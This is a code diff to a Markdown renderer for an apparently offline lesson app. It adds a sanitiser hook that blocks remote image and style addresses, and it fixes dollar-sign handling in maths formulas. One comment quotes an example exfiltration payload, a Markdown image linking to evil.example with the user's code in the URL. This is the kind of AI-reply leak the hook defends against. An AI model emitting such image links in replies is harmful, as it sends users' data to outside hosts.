@@ -3,8 +3,25 @@
 
 import { el } from "./dom.js";
 
+// Nothing in a lesson or an AI reply may load from the internet: a picture address can carry data out
+// (for example ![x](https://evil.example/?q=<your code>)), and the app must work offline anyway.
+// A picture or sound that is not part of the app is replaced by its description.
+const LOCAL_ADDRESS = /^(?:\/(?!\/)|\.{0,2}\/|#|data:image\/(?:png|gif|jpeg|webp);|blob:)/i;
+DOMPurify.addHook("afterSanitizeAttributes", (node) => {
+  for (const name of ["src", "srcset", "poster", "background"]) {
+    const value = node.getAttribute?.(name);
+    if (value && !LOCAL_ADDRESS.test(value.trim())) {
+      node.removeAttribute(name);
+      if (node.tagName === "IMG") node.setAttribute("alt", `[picture not loaded: ${node.getAttribute("alt") || "no description"}]`);
+    }
+  }
+  const style = node.getAttribute?.("style");
+  if (style && /url\s*\(|image-set|@import/i.test(style)) node.removeAttribute("style");
+});
+
 // Protect $...$ and $$...$$ from the Markdown parser, then render them with KaTeX.
-// \$ is an escaped dollar sign (money), not maths. Code spans and fences are left alone.
+// \$ is an escaped dollar sign (money), not maths. It can also be inside a formula:
+// $16 \times \$3 = \$48$. Code spans and fences are left alone.
 export function renderMarkdown(md, target) {
   const stash = [];
   // Step 1: swap each formula for a @@MATHn@@ marker. The split keeps the code parts at the odd
@@ -14,7 +31,7 @@ export function renderMarkdown(md, target) {
     if (i % 2 === 1) return part;
     return part
       .replace(/(?<!\\)\$\$([\s\S]+?)(?<!\\)\$\$/g, (_, tex) => `@@MATH${stash.push({ tex, display: true }) - 1}@@`)
-      .replace(/(?<!\\)\$([^\s$](?:[^$\n]*?[^\s$\\])?)\$/g, (_, tex) => `@@MATH${stash.push({ tex, display: false }) - 1}@@`);
+      .replace(/(?<!\\)\$((?:\\\$|[^\s$])(?:(?:\\\$|[^$\n])*?(?:\\\$|[^\s$\\]))?)\$/g, (_, tex) => `@@MATH${stash.push({ tex, display: false }) - 1}@@`);
   }).join("");
   // Step 2: Markdown to HTML, then remove anything unsafe (a lesson or an AI reply can hold any HTML).
   // data-block is kept: it marks where a lesson's exercises go (pages/lesson.js).
